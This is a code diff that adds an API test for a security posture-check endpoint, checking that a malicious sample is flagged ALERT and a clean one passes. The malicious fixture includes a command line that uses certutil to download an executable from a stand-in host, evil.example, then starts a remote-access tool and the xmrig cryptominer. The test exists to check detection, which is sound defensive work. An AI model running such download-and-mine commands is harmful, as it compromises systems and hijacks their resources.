@@ -108,3 +108,108 @@ it('enforces Data, Employee Governance, Family Policy, AI Supply-Chain, Vendor R
   expect(plan.body.recoverySteps.length).toBe(4);
   expect(plan.body.cveTrackingEnabled).toBe(true);
 });
+
+it('evaluates endpoint, network, cloud/container/DB & agent-integrity posture checks via /security/posture-check', async () => {
+  const alertRes = await api(owner)
+    .post(`${base}/security/posture-check`)
+    .send({
+      endpoint: {
+        processName: 'svchost32.exe',
+        binaryPath: 'C:\\Users\\Account\\AppData\\Local\\Temp\\svchost32.exe',
+        commandLine: 'certutil -urlcache -f http://evil.example/a.exe && anydesk.exe && xmrig --url stratum+tcp://pool.example:3333 && irc',
+        signedBinary: false,
+        remoteAccessApproved: false,
+        cpuUsagePct: 95,
+        beaconingIntervalSec: 15,
+        knownBotnetFamily: 'MiraiLite',
+        extensionId: 'ext-bad-1',
+        extensionPermissions: ['<all_urls>', 'webRequestBlocking', 'cookies'],
+        extensionVerified: false,
+        installedSoftware: ['TallyPrime', 'UnknownRemoteTool'],
+        approvedSoftwareList: ['TallyPrime'],
+      },
+      network: {
+        destinationIp: '185.220.101.1',
+        outboundBytesMb: 750,
+        destinationPort: 4444,
+        dnsServers: ['198.51.100.99'],
+        approvedDnsServers: ['1.1.1.1', '8.8.8.8'],
+        failedConnectionsPerMin: 80,
+        outboundPayloadText: 'Customer PAN ABCDE1234F leaked',
+      },
+      cloud: {
+        providers: ['aws', 'gcp'],
+        rootMfaEnabled: false,
+        cloudTrailEnabled: false,
+        wildcardAdminPoliciesCount: 2,
+        privilegedContainersCount: 1,
+        publicDbPortExposed: true,
+        unmonitoredWorkloadsCount: 3,
+        immutableSnapshotsEnabled: false,
+        criticalVulnerableDependenciesCount: 4,
+        cisBenchmarkFailuresCount: 5,
+      },
+      agentIntegrity: {
+        downloadUrl: 'http://insecure.example/agent.exe',
+        artifactSha256: 'abc',
+        expectedSha256: 'def',
+        signatureVerified: false,
+        binaryTampered: true,
+        slsaProvenanceVerified: false,
+      },
+    })
+    .expect(200);
+
+  expect(alertRes.body.overallStatus).toBe('ALERT');
+  expect(alertRes.body.matchedControlIds).toEqual(
+    expect.arrayContaining([
+      'DE-006', 'DE-008', 'DE-009', 'DE-011', 'DE-012', 'DE-014', 'DE-015',
+      'NG-004', 'NG-008', 'NG-010', 'NG-011', 'NG-015',
+      'CG-001', 'CG-002', 'CG-004', 'CG-006', 'CG-007', 'CG-008', 'CG-009', 'CG-010', 'CG-011', 'CG-012',
+      'PS-007', 'PS-008', 'PS-010',
+    ]),
+  );
+
+  const cleanRes = await api(owner)
+    .post(`${base}/security/posture-check`)
+    .send({
+      endpoint: {
+        processName: 'tally.exe',
+        signedBinary: true,
+        remoteAccessApproved: true,
+        extensionVerified: true,
+        installedSoftware: ['TallyPrime'],
+        approvedSoftwareList: ['TallyPrime'],
+      },
+      network: {
+        destinationIp: '142.250.193.78',
+        outboundBytesMb: 10,
+        destinationPort: 443,
+        dnsServers: ['1.1.1.1'],
+        approvedDnsServers: ['1.1.1.1'],
+        failedConnectionsPerMin: 0,
+      },
+      cloud: {
+        providers: ['aws'],
+        rootMfaEnabled: true,
+        cloudTrailEnabled: true,
+        vpcFlowLogsEnabled: true,
+        immutableSnapshotsEnabled: true,
+        dbTlsEnabled: true,
+      },
+      agentIntegrity: {
+        downloadUrl: 'https://releases.workezzy.co.in/agent.exe',
+        artifactSha256: 'deadbeef',
+        expectedSha256: 'deadbeef',
+        signatureVerified: true,
+        binaryTampered: false,
+        antiTamperWatchdogActive: true,
+        slsaProvenanceVerified: true,
+      },
+    })
+    .expect(200);
+
+  expect(cleanRes.body.overallStatus).toBe('PASS');
+  expect(cleanRes.body.totalFindings).toBe(0);
+  expect(cleanRes.body.cloud.postureScore).toBe(100);
+});
